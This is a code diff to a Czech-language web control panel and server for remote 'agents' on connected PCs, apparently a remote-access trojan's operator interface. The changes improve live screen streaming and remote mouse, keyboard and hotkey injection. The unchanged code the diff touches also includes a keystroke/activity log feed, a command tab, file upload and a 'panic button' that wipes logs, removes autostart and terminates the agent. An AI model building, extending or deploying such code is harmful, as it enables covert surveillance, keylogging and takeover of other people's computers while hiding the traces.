@@ -287,8 +287,8 @@ async def proxy_upload(agent_id: str = Form(...), parent: str = Form(...), files
 
 
 @app.get("/api/screen/frame", dependencies=[Depends(verify_auth)])
-async def proxy_screen_frame(agent_id: str, quality: int = 60, scale: float = 0.8):
-    data = await send_rpc(agent_id, "screen_frame", {"quality": quality, "scale": scale}, timeout=15.0)
+async def proxy_screen_frame(agent_id: str, quality: int = 55, scale: float = 0.7):
+    data = await send_rpc(agent_id, "screen_frame", {"quality": quality, "scale": scale}, timeout=20.0)
     img_bytes = base64.b64decode(data["b64"])
     return Response(
         content=img_bytes,
@@ -300,7 +300,9 @@ async def proxy_screen_frame(agent_id: str, quality: int = 60, scale: float = 0.
 @app.post("/api/screen/input", dependencies=[Depends(verify_auth)])
 async def proxy_screen_input(request: Request):
     body = await request.json()
-    agent_id = body.pop("agent_id")
+    agent_id = body.pop("agent_id", None)
+    if not agent_id:
+        raise HTTPException(status_code=400, detail="Chybí agent_id.")
     return await send_rpc(agent_id, "screen_input", body, timeout=10.0)
 
 
@@ -362,7 +364,7 @@ HTML_PAGE = """<!DOCTYPE html>
     .key-time { color: var(--accent); margin-right: 10px; }
     #remoteCanvas {
       max-width: 100%; max-height: 76vh; border-radius: 6px; cursor: crosshair;
-      border: 1px solid #1e293b;
+      border: 1px solid #1e293b; display: inline-block;
     }
     .screen-bar {
       display: flex; flex-wrap: wrap; gap: 8px; justify-content: center; margin-bottom: 10px;
@@ -415,7 +417,7 @@ HTML_PAGE = """<!DOCTYPE html>
     <section id="screenSection" style="display:none;">
       <div class="screen-bar">
         <button class="primary" onclick="toggleStream()" id="streamBtn">Spustit živý přenos</button>
-        <button onclick="fetchFrame()">Snímek hned</button>
+        <button onclick="fetchFrameOnce()">Snímek hned</button>
         <label style="display:inline-flex;align-items:center;gap:6px;font-size:0.88rem;">
           <input type="checkbox" id="followMouseChk" /> Sledovat pohyb myši
         </label>
@@ -432,7 +434,7 @@ HTML_PAGE = """<!DOCTYPE html>
         <button onclick="sendHotkey(['alt','tab'])">Alt+Tab</button>
       </div>
       <div id="screenWrap">
-        <img id="remoteCanvas" alt="Vzdálená obrazovka" />
+        <img id="remoteCanvas" alt="Klikni na Snímek hned nebo Spustit živý přenos" />
       </div>
     </section>
 
@@ -472,8 +474,10 @@ HTML_PAGE = """<!DOCTYPE html>
     let currentAgent = "";
     let currentPath = "";
     let streaming = false;
+    let fetchingFrame = false;
     let streamTimer = null;
     let lastMoveSent = 0;
+    let lastRenderedCount = -1;
 
     function setStatus(msg, isErr = false) {
       const el = document.getElementById("status");
@@ -482,40 +486,54 @@ HTML_PAGE = """<!DOCTYPE html>
     }
 
     async function refreshAgents() {
-      const res = await fetch("/api/agents");
-      const data = await res.json();
-      const sel = document.getElementById("agentSelect");
-      const prev = sel.value;
-      sel.innerHTML = "";
-      if (!data.agents.length) {
-        const opt = document.createElement("option");
-        opt.value = "";
-        opt.textContent = "Žádné připojené PC";
-        sel.appendChild(opt);
-        currentAgent = "";
-        document.getElementById("fileRows").innerHTML = "";
-        return;
-      }
-      for (const a of data.agents) {
-        const opt = document.createElement("option");
-        opt.value = a.id;
-        opt.textContent = `${a.hostname} — ${a.os}`;
-        sel.appendChild(opt);
-      }
-      if (data.agents.some(a => a.id === prev)) sel.value = prev;
-      currentAgent = sel.value;
-      if (!currentPath) loadDir("");
+      try {
+        const res = await fetch("/api/agents");
+        if (!res.ok) return;
+        const data = await res.json();
+        const sel = document.getElementById("agentSelect");
+        const prev = sel.value;
+        sel.innerHTML = "";
+        if (!data.agents.length) {
+          const opt = document.createElement("option");
+          opt.value = "";
+          opt.textContent = "Žádné připojené PC";
+          sel.appendChild(opt);
+          currentAgent = "";
+          document.getElementById("fileRows").innerHTML = "";
+          return;
+        }
+        for (const a of data.agents) {
+          const opt = document.createElement("option");
+          opt.value = a.id;
+          opt.textContent = `${a.hostname} — ${a.os}`;
+          sel.appendChild(opt);
+        }
+        if (data.agents.some(a => a.id === prev)) sel.value = prev;
+        const nextAgent = sel.value;
+        if (nextAgent && nextAgent !== currentAgent) {
+          currentAgent = nextAgent;
+          currentPath = "";
+          lastRenderedCount = -1;
+          loadDir("");
+          pollFeed();
+        } else if (!currentAgent && nextAgent) {
+          currentAgent = nextAgent;
+          loadDir("");
+          pollFeed();
+        }
+      } catch (e) {}
     }
 
     function onAgentChange() {
       currentAgent = document.getElementById("agentSelect").value;
       currentPath = "";
+      lastRenderedCount = -1;
       loadDir("");
       pollFeed();
     }
 
     async function triggerBlack(mode) {
-      if (!currentAgent) return;
+      if (!currentAgent) return setStatus("Žádné připojené PC.", true);
       const res = await fetch("/api/agents/black", {
         method: "POST",
         headers: { "Content-Type": "application/json" },
@@ -588,6 +606,7 @@ HTML_PAGE = """<!DOCTYPE html>
         body: JSON.stringify({ agent_id: currentAgent })
       });
       if (res.ok) {
+        lastRenderedCount = 0;
         document.getElementById("keyLogBox").innerHTML = "";
         setStatus("Log aktivit byl vymazán na webu i na PC.");
       } else {
@@ -606,6 +625,7 @@ HTML_PAGE = """<!DOCTYPE html>
       });
       if (res.ok) {
         currentAgent = "";
+        lastRenderedCount = -1;
         setStatus("PANIC BUTTON spuštěn: vše smazáno, autostart odebrán, agent ukončen.", true);
         document.getElementById("keyLogBox").innerHTML = "";
         document.getElementById("fileRows").innerHTML = "";
@@ -625,7 +645,11 @@ HTML_PAGE = """<!DOCTYPE html>
       document.getElementById("tabUserBtn").className = tab === "user" ? "tab-active" : "";
       document.getElementById("tabFeedBtn").className = tab === "feed" ? "tab-active" : "";
       if (tab !== "screen" && streaming) toggleStream();
-      if (tab === "feed") pollFeed();
+      if (tab === "screen" && currentAgent) fetchFrameOnce();
+      if (tab === "feed") {
+        lastRenderedCount = -1;
+        pollFeed();
+      }
       if (tab === "cmd") document.getElementById("cmdInput").focus();
       if (tab === "user") loadProcesses();
     }
@@ -636,10 +660,12 @@ HTML_PAGE = """<!DOCTYPE html>
         const res = await fetch(`/api/agents/feed?agent_id=${encodeURIComponent(currentAgent)}&t=${Date.now()}`);
         if (!res.ok) return;
         const data = await res.json();
+        const events = data.events || [];
+        if (events.length === lastRenderedCount) return;
+        lastRenderedCount = events.length;
         const box = document.getElementById("keyLogBox");
-        const atBottom = box.scrollHeight - box.scrollTop <= box.clientHeight + 50;
-        box.innerHTML = "";
-        for (const ev of data.events || []) {
+        const frag = document.createDocumentFragment();
+        for (const ev of events) {
           const row = document.createElement("div");
           row.className = "key-line";
           const tSpan = document.createElement("span");
@@ -648,9 +674,11 @@ HTML_PAGE = """<!DOCTYPE html>
           const xSpan = document.createElement("span");
           xSpan.textContent = ev.text || "";
           row.append(tSpan, xSpan);
-          box.appendChild(row);
+          frag.appendChild(row);
         }
-        if (atBottom) box.scrollTop = box.scrollHeight;
+        box.innerHTML = "";
+        box.appendChild(frag);
+        box.scrollTop = box.scrollHeight;
       } catch (e) {}
     }
 
@@ -762,10 +790,11 @@ HTML_PAGE = """<!DOCTYPE html>
       }
     }
 
-    async function fetchFrame() {
-      if (!currentAgent) return;
+    async function fetchFrameOnce() {
+      if (!currentAgent || fetchingFrame) return;
+      fetchingFrame = true;
       try {
-        const res = await fetch(`/api/screen/frame?agent_id=${encodeURIComponent(currentAgent)}&t=${Date.now()}`);
+        const res = await fetch(`/api/screen/frame?agent_id=${encodeURIComponent(currentAgent)}&quality=50&scale=0.65&t=${Date.now()}`);
         if (res.ok) {
           const blob = await res.blob();
           const url = URL.createObjectURL(blob);
@@ -775,110 +804,111 @@ HTML_PAGE = """<!DOCTYPE html>
           if (old && old.startsWith("blob:")) URL.revokeObjectURL(old);
         }
       } catch (e) {}
-      if (streaming) streamTimer = setTimeout(fetchFrame, 260);
+      finally {
+        fetchingFrame = false;
+      }
+    }
+
+    async function streamLoop() {
+      if (!streaming || !currentAgent) return;
+      await fetchFrameOnce();
+      if (streaming) {
+        streamTimer = setTimeout(streamLoop, 180);
+      }
     }
 
     function toggleStream() {
+      if (!currentAgent) return setStatus("Žádné připojené PC.", true);
       streaming = !streaming;
       document.getElementById("streamBtn").textContent = streaming ? "Zastavit přenos" : "Spustit živý přenos";
-      if (streaming) fetchFrame();
+      if (streaming) streamLoop();
       else clearTimeout(streamTimer);
+    }
+
+    async function postScreenInput(payload, labelForStatus = "") {
+      if (!currentAgent) return setStatus("Žádné připojené PC.", true);
+      try {
+        const res = await fetch("/api/screen/input", {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({ agent_id: currentAgent, ...payload })
+        });
+        if (!res.ok) {
+          const err = await res.json().catch(() => ({}));
+          setStatus(`Ovládání selhalo: ${err.detail || res.status}`, true);
+          return;
+        }
+        const data = await res.json().catch(() => ({}));
+        if (labelForStatus) {
+          const coords = (data.x !== undefined && data.y !== undefined) ? ` (${data.x}, ${data.y})` : "";
+          setStatus(`${labelForStatus}${coords}`);
+        }
+      } catch (e) {
+        setStatus("Chyba při odesílání ovládání.", true);
+      }
+    }
+
+    function getNormalizedCoords(e) {
+      const rect = e.target.getBoundingClientRect();
+      if (!rect.width || !rect.height) return null;
+      const nx = Math.max(0, Math.min(1, (e.clientX - rect.left) / rect.width));
+      const ny = Math.max(0, Math.min(1, (e.clientY - rect.top) / rect.height));
+      return { nx, ny };
     }
 
     const canvasEl = document.getElementById("remoteCanvas");
     canvasEl.addEventListener("click", async (e) => {
-      if (!currentAgent) return;
-      const rect = e.target.getBoundingClientRect();
-      const nx = (e.clientX - rect.left) / rect.width;
-      const ny = (e.clientY - rect.top) / rect.height;
-      await fetch("/api/screen/input", {
-        method: "POST",
-        headers: { "Content-Type": "application/json" },
-        body: JSON.stringify({ agent_id: currentAgent, type: "click", nx, ny, button: "left" })
-      });
+      const c = getNormalizedCoords(e);
+      if (!c) return;
+      await postScreenInput({ type: "click", nx: c.nx, ny: c.ny, button: "left" }, "Levé kliknutí");
     });
 
     canvasEl.addEventListener("contextmenu", async (e) => {
       e.preventDefault();
-      if (!currentAgent) return;
-      const rect = e.target.getBoundingClientRect();
-      const nx = (e.clientX - rect.left) / rect.width;
-      const ny = (e.clientY - rect.top) / rect.height;
-      await fetch("/api/screen/input", {
-        method: "POST",
-        headers: { "Content-Type": "application/json" },
-        body: JSON.stringify({ agent_id: currentAgent, type: "click", nx, ny, button: "right" })
-      });
+      const c = getNormalizedCoords(e);
+      if (!c) return;
+      await postScreenInput({ type: "click", nx: c.nx, ny: c.ny, button: "right" }, "Pravé kliknutí");
     });
 
     canvasEl.addEventListener("dblclick", async (e) => {
-      if (!currentAgent) return;
-      const rect = e.target.getBoundingClientRect();
-      const nx = (e.clientX - rect.left) / rect.width;
-      const ny = (e.clientY - rect.top) / rect.height;
-      await fetch("/api/screen/input", {
-        method: "POST",
-        headers: { "Content-Type": "application/json" },
-        body: JSON.stringify({ agent_id: currentAgent, type: "double_click", nx, ny })
-      });
+      const c = getNormalizedCoords(e);
+      if (!c) return;
+      await postScreenInput({ type: "double_click", nx: c.nx, ny: c.ny }, "Dvojklik");
     });
 
     canvasEl.addEventListener("mousemove", async (e) => {
       if (!currentAgent || !document.getElementById("followMouseChk").checked) return;
       const now = Date.now();
-      if (now - lastMoveSent < 120) return;
+      if (now - lastMoveSent < 140) return;
       lastMoveSent = now;
-      const rect = e.target.getBoundingClientRect();
-      const nx = (e.clientX - rect.left) / rect.width;
-      const ny = (e.clientY - rect.top) / rect.height;
-      fetch("/api/screen/input", {
-        method: "POST",
-        headers: { "Content-Type": "application/json" },
-        body: JSON.stringify({ agent_id: currentAgent, type: "move", nx, ny })
-      }).catch(() => {});
+      const c = getNormalizedCoords(e);
+      if (!c) return;
+      postScreenInput({ type: "move", nx: c.nx, ny: c.ny }, "");
     });
 
     async function sendScroll(dy) {
-      if (!currentAgent) return;
-      await fetch("/api/screen/input", {
-        method: "POST",
-        headers: { "Content-Type": "application/json" },
-        body: JSON.stringify({ agent_id: currentAgent, type: "scroll", dy })
-      });
+      await postScreenInput({ type: "scroll", dy }, dy > 0 ? "Kolečko nahoru" : "Kolečko dolů");
     }
 
     async function sendText() {
-      const txt = document.getElementById("typeTextInput").value;
-      if (!txt || !currentAgent) return;
-      await fetch("/api/screen/input", {
-        method: "POST",
-        headers: { "Content-Type": "application/json" },
-        body: JSON.stringify({ agent_id: currentAgent, type: "text", text: txt })
-      });
-      document.getElementById("typeTextInput").value = "";
+      const inp = document.getElementById("typeTextInput");
+      const txt = inp.value;
+      if (!txt) return;
+      await postScreenInput({ type: "text", text: txt }, "Text odeslán");
+      inp.value = "";
     }
 
     async function sendSpecialKey(key) {
-      if (!currentAgent) return;
-      await fetch("/api/screen/input", {
-        method: "POST",
-        headers: { "Content-Type": "application/json" },
-        body: JSON.stringify({ agent_id: currentAgent, type: "key", key })
-      });
+      await postScreenInput({ type: "key", key }, `Klávesa ${key}`);
     }
 
     async function sendHotkey(keys) {
-      if (!currentAgent) return;
-      await fetch("/api/screen/input", {
-        method: "POST",
-        headers: { "Content-Type": "application/json" },
-        body: JSON.stringify({ agent_id: currentAgent, type: "hotkey", keys })
-      });
+      await postScreenInput({ type: "hotkey", keys }, `Zkratka ${keys.join("+")}`);
     }
 
     refreshAgents();
-    setInterval(refreshAgents, 10000);
-    setInterval(pollFeed, 400);
+    setInterval(refreshAgents, 5000);
+    setInterval(pollFeed, 250);
   </script>
 </body>
 </html>
